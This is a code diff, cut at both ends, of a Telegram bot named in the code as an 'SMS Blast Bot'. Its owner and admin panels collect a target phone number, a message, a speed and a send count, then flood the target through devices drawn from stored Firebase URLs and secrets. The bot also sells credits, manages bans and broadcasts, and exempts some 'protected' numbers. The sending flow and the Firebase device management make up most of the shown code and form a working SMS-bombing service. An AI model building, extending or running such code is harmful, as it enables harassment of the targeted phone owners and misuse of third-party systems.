-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML"
-    )
-
-@R.callback_query(F.data == "user:pricing")
-async def user_pricing(cq: CallbackQuery, state: FSMContext):
-    d = load()
-    plans = d.get("pricing", {}).get("plans", [])
-    if not plans:
-        await cq.answer("❌ Koi plan available nahi hai!", show_alert=True)
-        return
-
-    lines = [f"{em(EMOJI_MONEY, '💰')} <b>Pricing Plans</b>\n"]
-    rows = []
-    for idx, plan in enumerate(plans):
-        lines.append(
-            f"\n{em(EMOJI_STAR, '⭐')} <b>{plan.get('name', 'Plan')}</b>\n"
-            f"  {em(EMOJI_MONEY, '💰')} Price: {plan.get('price', 'N/A')}\n"
-            f"  {em(EMOJI_GIFT, '🎁')} Credits: {plan.get('credits', 0)}"
-        )
-        if plan.get("link"):
-            rows.append([btn_url(f"ʙᴜʏ {plan.get('name', 'Plan')}", plan["link"], EMOJI_MONEY, "💰")])
-
-    rows.append([btn("ʙᴀᴄᴋ", "user:home", EMOJI_GEAR, "🔙")])
-    await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
-
-@R.callback_query(F.data == "user:info")
-async def user_info(cq: CallbackQuery, state: FSMContext):
-    await cq.message.edit_text(
-        f"{em(EMOJI_GEAR, 'ℹ️')} <b>Bot Info</b>\n\n"
-        f"{em(EMOJI_ROCKET, '🚀')} Version: {_VERSION}\n"
-        f"{em(EMOJI_CROWN, '👑')} Owner: {SUPER_ADMIN_NAME}\n"
-        f"{em(EMOJI_STAR, '🔗')} Contact: {SUPER_ADMIN_LINK}",
-        reply_markup=kb([(f"{sc('home')}", "user:home")]),
-        parse_mode="HTML",
-        disable_web_page_preview=True
-    )
-
-@R.callback_query(F.data == "user:home")
-async def user_home(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
-    d = load()
-    uid = cq.from_user.id
-    await cq.message.edit_text(user_home_text(uid, d), reply_markup=user_kb(), parse_mode="HTML")
+# ============ OWNER PANEL ============
+@R.callback_query(F.data.in_({"owner:home","owner:refresh"}))
+async def owner_home(cq, state):
+    await state.clear(); d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    try: await cq.message.edit_text(owner_text(d), reply_markup=owner_kb(d), parse_mode="HTML")
+    except TelegramBadRequest: pass
 
 @R.callback_query(F.data == "admin:home")
-async def admin_home(cq: CallbackQuery, state: FSMContext):
-    await state.clear()
+async def admin_home(cq, state):
+    await state.clear(); d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin only!", show_alert=True); return
+    try: await cq.message.edit_text(admin_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "admin:refresh")
+async def admin_refresh(cq, state):
     d = load()
-    if not is_admin(cq.from_user.id, d):
-        await cq.answer("🚫 Admin only!", show_alert=True)
-        return
-    await cq.message.edit_text(admin_panel_text(d), reply_markup=admin_kb(d), parse_mode="HTML")
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin only!", show_alert=True); return
+    await cq.answer("🔄")
+    try: await cq.message.edit_text(admin_text(load()), reply_markup=admin_kb(load()), parse_mode="HTML")
+    except TelegramBadRequest: pass
 
-@R.callback_query(F.data.in_({"user:cancel", "noop"}))
-async def user_cancel(cq: CallbackQuery, state: FSMContext):
-    await cq.answer()
+@R.callback_query(F.data.in_({"owner:free:on","owner:free:off"}))
+async def owner_free(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    d["free_mode"] = (cq.data == "owner:free:on"); save(d)
+    await cq.answer(f"✅ {'ON' if d['free_mode'] else 'OFF'}")
+    try: await cq.message.edit_text(owner_text(load()), reply_markup=owner_kb(load()), parse_mode="HTML")
+    except TelegramBadRequest: pass
 
-async def main():
-    bot = Bot(token=BOT_TOKEN, default=DefaultBotProperties(parse_mode="HTML"))
-    storage = MemoryStorage()
-    dp = Dispatcher(storage=storage)
-    dp.include_router(R)
+# ============ OWNER SEND ============
+@R.callback_query(F.data == "owner:send")
+async def owner_send(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await state.set_state(S.owner_send_number)
+    await cq.message.edit_text(f"{em(EMOJI_CROWN,'👑')} <b>Owner SMS</b>\n\n{em(EMOJI_PHONE,'📞')} <b>1/4</b>\nTarget:",
+        reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
 
-    asyncio.create_task(background_firebase_scanner(bot))
+@R.message(S.owner_send_number)
+async def o_num(msg, state):
+    n = msg.text.strip()
+    if not n.replace("+","").replace(" ","").isdigit() or len(n) < 7:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid:"); return
+    await state.update_data(number=n); await state.set_state(S.owner_send_message)
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} {n}\n\n{em(EMOJI_STAR,'💬')} <b>2/4</b>",
+        reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
 
-    log.info(f"🚀 Starting SMS Blast Bot {_VERSION}")
+@R.message(S.owner_send_message)
+async def o_msg(msg, state):
+    await state.update_data(message=msg.text.strip()); await state.set_state(S.owner_send_speed)
+    await msg.answer(f"{em(EMOJI_ROCKET,'⚡')} <b>3/4 — Speed</b>", reply_markup=speed_kb("owner"), parse_mode="HTML")
+
+@R.callback_query(F.data.in_({"owner:speed:fast","owner:speed:medium","owner:speed:slow"}))
+async def o_sp(cq, state):
+    mp = {"owner:speed:fast":SPEED_FAST,"owner:speed:medium":SPEED_MEDIUM,"owner:speed:slow":SPEED_SLOW}
+    sel = mp.get(cq.data, SPEED_MEDIUM)
+    await state.update_data(send_speed=sel); await state.set_state(S.owner_send_count)
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'📊')} <b>4/4 — Count</b>\n🔥 Devices: {len(get_cached_devices())}",
+        reply_markup=kb([(sc("cancel"), "owner:home")]), parse_mode="HTML")
+
+@R.message(S.owner_send_count)
+async def o_cnt(msg, state):
+    fsmd = await state.get_data()
     try:
-        await dp.start_polling(bot, allowed_updates=dp.resolve_used_update_types())
-    finally:
-        await bot.session.close()
+        cnt = int(msg.text.strip())
+        if cnt < 1: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid:"); return
+    await state.clear()
+    devices = get_cached_devices()
+    if not devices: await msg.answer(f"{em(EMOJI_WARNING,'😴')} Refresh first!", reply_markup=kb([(sc("owner"),"owner:home")]), parse_mode="HTML"); return
+    await run_blast(msg.bot, msg, msg.from_user.id, fsmd.get("number",""), fsmd.get("message",""), cnt, devices, fsmd.get("send_speed", SPEED_DEFAULT))
+
+# ============ ADMIN SEND ============
+@R.callback_query(F.data == "admin:send")
+async def a_send(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin only!", show_alert=True); return
+    await state.set_state(S.admin_send_number)
+    await cq.message.edit_text(f"{em(EMOJI_SHIELD,'🛡')} <b>Admin SMS</b>\n\n📞 <b>1/4</b>\nTarget:",
+        reply_markup=kb([(sc("cancel"), "admin:home")]), parse_mode="HTML")
+
+@R.message(S.admin_send_number)
+async def a_num(msg, state):
+    n = msg.text.strip()
+    if not n.replace("+","").replace(" ","").isdigit() or len(n) < 7:
+        await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid:"); return
+    d = load()
+    if n in PROTECTED_NUMBERS and not is_owner(msg.from_user.id, d) and msg.from_user.id != PROTECTED_NUMBERS[n]:
+        await msg.answer(f"{em(EMOJI_LOCK,'🔒')} Protected!", parse_mode="HTML"); return
+    await state.update_data(number=n); await state.set_state(S.admin_send_message)
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} {mask_num(n)}\n\n{em(EMOJI_STAR,'💬')} <b>2/4</b>",
+        reply_markup=kb([(sc("cancel"), "admin:home")]), parse_mode="HTML")
+
+@R.message(S.admin_send_message)
+async def a_msg(msg, state):
+    await state.update_data(message=msg.text.strip()); await state.set_state(S.admin_send_speed)
+    await msg.answer(f"{em(EMOJI_ROCKET,'⚡')} <b>3/4 — Speed</b>", reply_markup=speed_kb("admin"), parse_mode="HTML")
+
+@R.callback_query(F.data.in_({"admin:speed:fast","admin:speed:medium","admin:speed:slow"}))
+async def a_sp(cq, state):
+    mp = {"admin:speed:fast":SPEED_FAST,"admin:speed:medium":SPEED_MEDIUM,"admin:speed:slow":SPEED_SLOW}
+    sel = mp.get(cq.data, SPEED_MEDIUM)
+    await state.update_data(send_speed=sel); await state.set_state(S.admin_send_count)
+    await cq.message.edit_text(f"{em(EMOJI_STAR,'📊')} <b>4/4 — Count</b>\n🔥 Devices: {len(get_cached_devices())}",
+        reply_markup=kb([(sc("cancel"), "admin:home")]), parse_mode="HTML")
+
+@R.message(S.admin_send_count)
+async def a_cnt(msg, state):
+    fsmd = await state.get_data()
+    try:
+        cnt = int(msg.text.strip())
+        if cnt < 1: raise ValueError
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid:"); return
+    await state.clear()
+    devices = get_cached_devices()
+    if not devices: await msg.answer(f"{em(EMOJI_WARNING,'😴')} Refresh first!", reply_markup=kb([(sc("admin"),"admin:home")]), parse_mode="HTML"); return
+    await run_blast(msg.bot, msg, msg.from_user.id, fsmd.get("number",""), fsmd.get("message",""), cnt, devices, fsmd.get("send_speed", SPEED_DEFAULT))
+
+# ============ FIREBASE ============
+@R.callback_query(F.data.startswith("owner:fb:menu"))
+async def fb_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await state.clear()
+    parts = cq.data.split(":"); page = int(parts[3]) if len(parts) > 3 else 0
+    try: await cq.message.edit_text(
+        f"{em(EMOJI_FIRE,'🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases',[]))}</b>\n<i>🔑 = auth, 🌐 = public</i>",
+        reply_markup=fb_menu_kb(d, page), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:fb:refresh")
+async def fb_refresh(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await cq.answer("🔄 Scanning...", show_alert=False)
+    try:
+        devs = await get_devices(d, force=True)
+        await cq.answer(f"✅ {len(devs)} devices online", show_alert=True)
+    except Exception as e: await cq.answer(f"❌ {str(e)[:50]}", show_alert=True)
+    d = load()
+    try: await cq.message.edit_text(f"{em(EMOJI_FIRE,'🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases',[]))}</b>",
+        reply_markup=fb_menu_kb(d, 0), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data.startswith("owner:fb:copy:"))
+async def fb_copy(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    fid = cq.data.split("owner:fb:copy:", 1)[1]
+    fb = next((f for f in d.get("firebases",[]) if f["id"] == fid), None)
+    if not fb: await cq.answer("❌ Not found", show_alert=True); return
+    txt = f"{fb.get('label','')} | {fb.get('url','')}"
+    if fb.get("secret"): txt += f" | {fb['secret']}"
+    safe = txt.replace("&","&amp;").replace("<","&lt;").replace(">","&gt;")
+    await cq.answer("📋 Copied!")
+    try: await cq.message.answer(f"📋 <b>Firebase:</b>\n\n<code>{safe}</code>", parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data.startswith("owner:fb:del:"))
+async def fb_del(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    parts = cq.data.split(":"); fid = parts[3]; page = int(parts[4]) if len(parts) > 4 else 0
+    if del_fb(fid):
+        FB_DEVICE_COUNTS.pop(fid, None); await cq.answer("🗑 Removed!")
+    else: await cq.answer("❌ Not found", show_alert=True)
+    d = load()
+    try: await cq.message.edit_text(f"{em(EMOJI_FIRE,'🔥')} <b>Firebase Manager</b>\n\nTotal: <b>{len(d.get('firebases',[]))}</b>",
+        reply_markup=fb_menu_kb(d, page), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:fb:add")
+async def fb_add(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await state.set_state(S.add_firebase)
+    await cq.message.edit_text(f"{em(EMOJI_FIRE,'🔥')} <b>Add Firebase</b>\n\nFormat:\n<code>URL | label | secret</code>\n(label & secret optional)\n\nExample:\n<code>https://abc.firebaseio.com | MyDB | mysecret</code>",
+        reply_markup=kb([(sc("cancel"), "owner:fb:menu:0")]), parse_mode="HTML")
+
+@R.message(S.add_firebase)
+async def fb_add_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    text = msg.text.strip(); parts = [p.strip() for p in text.split("|")]
+    url = parts[0].rstrip("/")
+    if not url.startswith("http"): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Invalid URL"); return
+    fb = {"id":f"fb_{int(time.time()*1000)}_{random.randint(100,999)}","url":url,
+          "label":parts[1] if len(parts) > 1 else url[:40],"secret":parts[2] if len(parts) > 2 else ""}
+    upsert_fb(fb); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Added: <b>{fb['label']}</b>",
+        reply_markup=kb([(sc("back"), "owner:fb:menu:0")]), parse_mode="HTML")
+
+@R.callback_query(F.data == "owner:fb:add_file")
+async def fb_file(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await state.set_state(S.add_firebase_file)
+    await cq.message.edit_text(f"{em(EMOJI_FIRE,'🔥')} <b>Bulk Import</b>\n\n.txt file bhejo. Har line:\n<code>URL | label | secret</code>",
+        reply_markup=kb([(sc("cancel"), "owner:fb:menu:0")]), parse_mode="HTML")
+
+@R.message(S.add_firebase_file)
+async def fb_file_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    if not msg.document: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Send .txt"); return
+    try:
+        f = await msg.bot.get_file(msg.document.file_id)
+        path = f"/tmp/fb_{msg.from_user.id}.txt"
+        await msg.bot.download_file(f.file_path, path)
+        new_fbs = []
+        with open(path, "r", encoding="utf-8") as fh:
+            for line in fh:
+                line = line.strip()
+                if not line or line.startswith("#"): continue
+                parts = [p.strip() for p in line.split("|")]
+                url = parts[0].rstrip("/")
+                if not url.startswith("http"): continue
+                new_fbs.append({"id":f"fb_{int(time.time()*1000)}_{random.randint(100,999)}","url":url,
+                    "label":parts[1] if len(parts) > 1 else url[:40],"secret":parts[2] if len(parts) > 2 else ""})
+        os.remove(path); n = bulk_import_fb(new_fbs); await state.clear()
+        await msg.answer(f"{em(EMOJI_CHECK,'✅')} Imported <b>{n}</b> firebases.",
+            reply_markup=kb([(sc("back"), "owner:fb:menu:0")]), parse_mode="HTML")
+    except Exception as e:
+        await state.clear(); await msg.answer(f"{em(EMOJI_CROSS,'❌')} Error: {str(e)[:100]}")
+
+# ============ VIDEOS ============
+@R.callback_query(F.data == "owner:videos:menu")
+async def videos_menu(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Access!", show_alert=True); return
+    try: await cq.message.edit_text(f"{em(EMOJI_VIDEO,'📹')} <b>Video Manager</b>\n\nTotal: <b>{len(d.get('videos',[]))}</b>",
+        reply_markup=videos_kb(d), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:videos:add")
+async def videos_add(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Access!", show_alert=True); return
+    await state.set_state(S.add_video)
+    await cq.message.edit_text(f"{em(EMOJI_VIDEO,'📹')} <b>Add Video</b>\n\nVideo bhejo:",
+        reply_markup=kb([(sc("cancel"), "owner:videos:menu")]), parse_mode="HTML")
+
+@R.message(S.add_video)
+async def videos_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    fid = None
+    if msg.video: fid = msg.video.file_id
+    elif msg.document and msg.document.mime_type and msg.document.mime_type.startswith("video"): fid = msg.document.file_id
+    elif msg.text: fid = msg.text.strip()
+    if not fid: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Send valid video"); return
+    d.setdefault("videos", []).append(fid); save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Saved!", reply_markup=videos_kb(load()), parse_mode="HTML")
+
+@R.callback_query(F.data.startswith("owner:videos:del:"))
+async def videos_del(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Access!", show_alert=True); return
+    idx = int(cq.data.split(":")[-1]); vids = d.get("videos", [])
+    if 0 <= idx < len(vids): vids.pop(idx); d["videos"] = vids; save(d); await cq.answer("🗑 Removed!")
+    await videos_menu(cq, state)
+
+@R.callback_query(F.data == "owner:videos:bulk_del")
+async def videos_bulk(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Access!", show_alert=True); return
+    d["videos"] = []; save(d); await cq.answer("🗑 All deleted!", show_alert=True)
+    await videos_menu(cq, state)
+
+@R.callback_query(F.data == "user:random_video")
+async def user_video(cq, state):
+    d = load()
+    if not d.get("videos"): await cq.answer("❌ No videos!", show_alert=True); return
+    await cq.answer("📹 Sending...")
+    await send_rand_video(cq.bot, cq.message.chat.id, caption=f"{em(EMOJI_VIDEO,'📹')} Enjoy!")
+
+# ============ OWNERS ============
+@R.callback_query(F.data == "owner:owners:menu")
+async def owners_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    try: await cq.message.edit_text(f"{em(EMOJI_CROWN,'👑')} <b>Super Admins</b>\n\nTotal: <b>{len(d.get('owners',[]))}</b>/6",
+        reply_markup=owners_menu_kb(d), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:owners:add")
+async def owners_add(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    if len(d.get("owners", [])) >= 6: await cq.answer("❌ Max 6!", show_alert=True); return
+    await state.set_state(S.add_owner)
+    await cq.message.edit_text(f"{em(EMOJI_CROWN,'👑')} <b>Add Super Admin</b>\n\nUser ID:",
+        reply_markup=kb([(sc("cancel"), "owner:owners:menu")]), parse_mode="HTML")
+
+@R.message(S.add_owner)
+async def owners_add_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try: uid = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if uid in d.get("owners", []): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Already!"); await state.clear(); return
+    d["owners"].append(uid); save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Added: <code>{uid}</code>", reply_markup=owners_menu_kb(load()), parse_mode="HTML")
+
+@R.callback_query(F.data.startswith("owner:owners:del:"))
+async def owners_del(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    t = int(cq.data.split(":")[-1])
+    if t == MAIN_OWNER: await cq.answer("❌ Main!", show_alert=True); return
+    if t in d.get("owners", []): d["owners"].remove(t); save(d); await cq.answer(f"✅ Removed")
+    await owners_menu(cq, state)
+
+# ============ ADMINS ============
+@R.callback_query(F.data == "owner:admins:menu")
+async def admins_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    try: await cq.message.edit_text(f"{em(EMOJI_SHIELD,'🛡')} <b>Admins</b>\n\nTotal: <b>{len(d.get('admins',[]))}</b>",
+        reply_markup=admins_menu_kb(d), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:admins:add")
+async def admins_add(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    await state.set_state(S.add_admin)
+    await cq.message.edit_text(f"{em(EMOJI_SHIELD,'🛡')} <b>Add Admin</b>\n\nUser ID:",
+        reply_markup=kb([(sc("cancel"), "owner:admins:menu")]), parse_mode="HTML")
+
+@R.message(S.add_admin)
+async def admins_add_done(msg, state):
+    d = load()
+    if not is_owner(msg.from_user.id, d): await state.clear(); return
+    try: uid = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if uid in d.get("admins", []): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Already!"); await state.clear(); return
+    d.setdefault("admins", []).append(uid); save(d); await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Admin: <code>{uid}</code>", reply_markup=admins_menu_kb(load()), parse_mode="HTML")
+
+@R.callback_query(F.data.startswith("owner:admins:del:"))
+async def admins_del(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    t = int(cq.data.split(":")[-1])
+    if t in d.get("admins", []): d["admins"].remove(t); save(d); await cq.answer(f"✅ Removed")
+    await admins_menu(cq, state)
+
+# ============ USERS ============
+@R.callback_query(F.data == "owner:users:list")
+async def owner_users(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    text, mk = users_kb(d, "owner", 0)
+    try: await cq.message.edit_text(text, reply_markup=mk, parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data.startswith("owner:users:pg:"))
+async def owner_users_pg(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner only!", show_alert=True); return
+    page = int(cq.data.split(":")[-1]); text, mk = users_kb(d, "owner", page)
+    try: await cq.message.edit_text(text, reply_markup=mk, parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "admin:users:list")
+async def admin_users(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    text, mk = users_kb(d, "admin", 0)
+    try: await cq.message.edit_text(text, reply_markup=mk, parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data.startswith("admin:users:pg:"))
+async def admin_users_pg(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    page = int(cq.data.split(":")[-1]); text, mk = users_kb(d, "admin", page)
+    try: await cq.message.edit_text(text, reply_markup=mk, parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+# ============ BAN ============
+@R.callback_query(F.data.in_({"owner:ban","admin:ban"}))
+async def ban_start(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    prefix = "owner" if cq.data.startswith("owner") else "admin"
+    await state.set_state(S.ban_user)
+    await cq.message.edit_text(f"{em(EMOJI_CROSS,'🚫')} <b>Ban User</b>\n\nUser ID:",
+        reply_markup=kb([(sc("cancel"), f"{prefix}:home")]), parse_mode="HTML")
+
+@R.message(S.ban_user)
+async def ban_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    try: uid = int(msg.text.strip())
+    except: await msg.answer(f"{em(EMOJI_CROSS,'❌')} Valid ID"); return
+    if is_owner(uid, d): await msg.answer(f"{em(EMOJI_CROSS,'❌')} Cannot ban owner!"); await state.clear(); return
+    d.setdefault("banned", [])
+    if uid not in d["banned"]: d["banned"].append(uid); save(d)
+    await state.clear()
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Banned: <code>{uid}</code>", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+@R.callback_query(F.data.in_({"owner:unban:menu","admin:unban:menu"}))
+async def unban_menu(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    prefix = "owner" if cq.data.startswith("owner") else "admin"
+    try: await cq.message.edit_text(f"{em(EMOJI_CHECK,'✅')} <b>Unban</b>\n\nBanned: <b>{len(d.get('banned',[]))}</b>",
+        reply_markup=unban_kb(d, prefix), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data.regexp(r"^(owner|admin):unban:do:\d+$"))
+async def unban_do(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    t = int(cq.data.split(":")[-1])
+    if t in d.get("banned", []): d["banned"].remove(t); save(d); await cq.answer(f"✅ Unbanned", show_alert=True)
+    await unban_menu(cq, state)
+
+# ============ BROADCAST ============
+@R.callback_query(F.data.in_({"owner:broadcast","admin:broadcast"}))
+async def bc_start(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    prefix = "owner" if cq.data.startswith("owner") else "admin"
+    await state.set_state(S.broadcast)
+    await cq.message.edit_text(f"{em(EMOJI_BELL,'📢')} <b>Broadcast</b>\n\nMessage:",
+        reply_markup=kb([(sc("cancel"), f"{prefix}:home")]), parse_mode="HTML")
+
+@R.message(S.broadcast)
+async def bc_done(msg, state):
+    d = load()
+    if not is_admin(msg.from_user.id, d): await state.clear(); return
+    txt = msg.text.strip(); await state.clear()
+    await msg.answer(f"{em(EMOJI_ROCKET,'🚀')} Broadcasting to {len(d.get('users',{}))}...")
+    ok = fail = 0
+    for uid_str in d.get("users", {}):
+        try: await msg.bot.send_message(int(uid_str), txt, parse_mode="HTML"); ok += 1
+        except: fail += 1
+        await asyncio.sleep(0.05)
+    await msg.answer(f"{em(EMOJI_CHECK,'✅')} Done\n📤 {ok} | ❌ {fail}", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+
+# ============ STATS ============
+@R.callback_query(F.data.in_({"owner:stats","admin:stats"}))
+async def stats_view(cq, state):
+    d = load()
+    if not is_admin(cq.from_user.id, d): await cq.answer("🚫 Admin!", show_alert=True); return
+    prefix = "owner" if cq.data.startswith("owner") else "admin"
+    try: await cq.message.edit_text(api_stats_text(d), reply_markup=kb([(sc("back"), f"{prefix}:home")]), parse_mode="HTML")
+    except TelegramBadRequest: pass
+
+@R.callback_query(F.data == "owner:activity")
+async def activity(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    logs = d.get("activity_log", [])[-15:]
+    if not logs:
+        try: await cq.message.edit_text(f"{em(EMOJI_GEAR,'📜')} Empty", reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+        except: pass
+        return
+    lines = [f"{em(EMOJI_GEAR,'📜')} <b>Last 15</b>\n"]
+    for e in reversed(logs):
+        lines.append(f"• <b>{e.get('action','?')}</b> — {e.get('uid','?')} — {fmt_time(e.get('timestamp',0))}\n  <i>{e.get('details','')[:60]}</i>")
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=kb([(sc("back"), "owner:home")]), parse_mode="HTML")
+    except: pass
+
+# ============ PRICING ============
+@R.callback_query(F.data == "owner:pricing:menu")
+async def pricing_menu(cq, state):
+    d = load()
+    if not is_owner(cq.from_user.id, d): await cq.answer("🚫 Owner!", show_alert=True); return
+    plans = d.get("pricing", {}).get("plans", [])
+    lines = [f"{em(EMOJI_MONEY,'💳')} <b>Pricing</b>\n"]
+    if not plans: lines.append("<i>No plans</i>")
+    for i, p in enumerate(plans, 1):
+        lines.append(f"{i}. <b>{p.get('name','?')}</b> — {p.get('credits',0)} cr — ₹{p.get('price',0)}")
+    rows = [[btn("ᴀᴅᴅ ᴘʟᴀɴ","owner:pricing:add",EMOJI_CHECK,"➕")]]
+    for i in range(len(plans)): rows.append([btn(f"ᴅᴇʟ #{i+1}",f"owner:pricing:del:{i}",EMOJI_CROSS,"🗑")])
+    rows.append([btn("ʙᴀᴄᴋ","owner:home",EMOJI_GEAR,"🔙")])
+    try: await cq.message.edit_text("\n".join(lines), reply_markup=InlineKeyboardMarkup(inline_keyboard=rows), parse_mode="HTML")
+    except: pass
+
+@R.callback_query(F.data == "owner:pricing:add")
+async def pricing_add(cq, state):
+    await state.set_state(S.add_plan_name)
+    await cq.message.edit_text(f"💳 <b>Plan 1/4</b>\n\nName:", reply_markup=kb([(sc("cancel"), "owner:pricing:menu")]), parse_mode="HTML")
+
+@R.message(S.add_plan_name)
+async def p_name(msg, state):
+    await state.update_data(plan_name=msg.text.strip()); await state.set_state(S.add_plan_price)
+    await msg.answer(f"💳 <b>Plan 2/4</b>\n\nPrice (₹):")
+
+@R.message(S.add_plan_price)
+async def p_price(msg, state):
+    try: p = float(msg.text.strip())
+    except: await msg.answer("❌ Number:"); return
+    await state.update_data(plan_price=p); await state.set_state(S.add_plan_credits)
+    await msg.answer(f"💳 <b>Plan 3/4</b>\n\nCredits:")
+
+@R.message(S.add_plan_credits)
+async def p_credits(msg, state):
+    try: c = int(msg.text.strip())
+    except: await msg.answer("❌ Number:"); return
+    await state.update_data(plan_credits=c); await state.set_state(S.add_plan_link)
+    await msg.answer(f"💳 <b>Plan 4/4</b>\n\nPayment link (or /skip):")
+
+@R.message(S.add_plan_link)
+async def p_link(msg, state):
+    fsmd = await state.get_data()
+    link = "" if msg.text.strip().lower() == "/skip" else msg.text.strip()
+    d = load()
+    d.setdefault("pricing", {}).setdefault("plans", []).append({
